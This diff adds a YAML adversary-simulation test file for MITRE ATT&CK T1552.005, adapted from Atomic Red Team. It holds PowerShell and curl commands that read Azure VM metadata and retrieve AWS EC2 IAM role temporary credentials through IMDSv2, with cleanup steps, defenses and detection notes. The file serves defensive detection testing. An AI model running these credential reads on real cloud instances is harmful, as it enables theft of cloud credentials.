@@ -1,0 +1,129 @@
+attack_technique: T1552.005
+display_name: 'Unsecured Credentials: Cloud Instance Metadata API'
+tactics:
+  - credential-access
+description: Adversaries query a cloud instance's metadata service from inside it to read configuration and the
+  temporary credentials of the attached role.
+defenses:
+  - Enforcing IMDSv2 (hop limit 1) on AWS and least-privilege instance roles.
+  - Blocking metadata access from containers and untrusted processes.
+tests:
+  - id: 69b26b22-6a63-4557-90b8-9fbd57fbd1f2
+    name: Azure instance metadata read from the metadata service
+    description: Reads the instance metadata of an Azure VM from http://169.254.169.254/metadata/instance with the
+      Metadata header.
+    source:
+      type: art
+      art_guid: cc99e772-4e18-4f1f-b422-c5cdd1bfd7b7
+      art_name: Azure - Dump Azure Instance Metadata from Virtual Machines
+      changes: Runs on the Azure VM itself and is skipped where the metadata service does not answer; the output goes
+        to a private file and is deleted in cleanup; success checks the metadata was saved.
+    platforms:
+      - azure
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      output_file:
+        description: Where to save the metadata.
+        type: path
+        default: $env:TEMP\simtest-T1552.005-azure-metadata.json
+      metadata_url:
+        description: Instance metadata endpoint.
+        type: url
+        default: http://169.254.169.254/metadata/instance?api-version=2021-02-01
+    dependencies:
+      - check: try { Invoke-RestMethod -Headers @{"Metadata"="true"} -Uri "#{metadata_url}" -TimeoutSec 3 | Out-Null;
+          exit 0 } catch { exit 1 }
+        shell: powershell
+        description: The Azure instance metadata service answers (the test runs on an Azure VM)
+    execute:
+      shell: powershell
+      command: |
+        try { $m = Invoke-RestMethod -Headers @{"Metadata"="true"} -Method GET -Uri "#{metadata_url}" -TimeoutSec 5 } catch { Write-Error $_; exit 1 }
+        $m | ConvertTo-Json -Depth 64 | Set-Content "#{output_file}"
+        Write-Output "metadata for VM $($m.compute.name) saved"
+        exit 0
+    success_criteria: The VM's metadata is saved.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "#{output_file}" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{output_file}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Processes other than the cloud agent requesting 169.254.169.254 (security-credentials or metadata/identity
+        paths), especially scripts and shells; IMDSv2 token requests followed by credential reads.
+      false_positives: Cloud agents, SDKs and configuration tools read metadata constantly; shell and PowerShell requests
+        for credentials are rarer.
+    references:
+      - https://attack.mitre.org/techniques/T1552/005/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.005/T1552.005.yaml
+
+  - id: abc53955-d891-41cc-b273-a3b6a87e46f0
+    name: EC2 role credentials read from the metadata service with IMDSv2
+    description: Gets an IMDSv2 session token, finds the instance's IAM role and reads its temporary credentials from
+      the EC2 metadata service with curl.
+    source:
+      type: art
+      art_guid: c9aa1ca4-04df-4623-adac-1f199ca5ce42
+      art_name: AWS - Retrieve EC2 IAM Role Credentials via IMDSv2
+      changes: Runs on the EC2 instance itself and is skipped where IMDSv2 does not answer; the credentials go to
+        a file only the user can read, are never printed (ART prints them) and are deleted in cleanup; success checks
+        credentials were returned.
+    platforms:
+      - aws
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      metadata_endpoint:
+        description: Metadata service.
+        type: url
+        default: http://169.254.169.254
+      token_ttl:
+        description: IMDSv2 token lifetime in seconds.
+        type: integer
+        default: '21600'
+      output_file:
+        description: Where to save the credentials.
+        type: path
+        default: ${TMPDIR:-/tmp}/simtest-T1552.005_aws_imds_creds.json
+    dependencies:
+      - check: 'command -v curl >/dev/null 2>&1 && [ -n "$(curl -s --connect-timeout 2 -m 5 -X PUT "#{metadata_endpoint}/latest/api/token"
+          -H "X-aws-ec2-metadata-token-ttl-seconds: 60")" ]'
+        shell: sh
+        description: curl is installed and the EC2 metadata service answers IMDSv2 (the test runs on an EC2 instance)
+    sensitive_output: true
+    execute:
+      shell: sh
+      command: |
+        umask 077
+        token=$(curl -s --connect-timeout 2 -m 5 -X PUT "#{metadata_endpoint}/latest/api/token" -H "X-aws-ec2-metadata-token-ttl-seconds: #{token_ttl}")
+        role=$(curl -s --connect-timeout 2 -m 5 -H "X-aws-ec2-metadata-token: $token" "#{metadata_endpoint}/latest/meta-data/iam/security-credentials/")
+        [ -n "$role" ] || { echo "the instance has no IAM role"; exit 1; }
+        curl -s --connect-timeout 2 -m 5 -H "X-aws-ec2-metadata-token: $token" "#{metadata_endpoint}/latest/meta-data/iam/security-credentials/$role" -o "#{output_file}"
+        grep -q AccessKeyId "#{output_file}" || exit 1
+        echo "temporary credentials for role $role retrieved (kept in a private file)"
+    success_criteria: The metadata service returns the role's credentials.
+    cleanup:
+      shell: sh
+      command: rm -f "#{output_file}"
+      verify: '[ ! -e "#{output_file}" ]'
+    analyst_notes:
+      triage: Processes other than the cloud agent requesting 169.254.169.254 (security-credentials or metadata/identity
+        paths), especially scripts and shells; IMDSv2 token requests followed by credential reads.
+      false_positives: Cloud agents, SDKs and configuration tools read metadata constantly; shell and PowerShell requests
+        for credentials are rarer.
+    references:
+      - https://attack.mitre.org/techniques/T1552/005/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.005/T1552.005.yaml
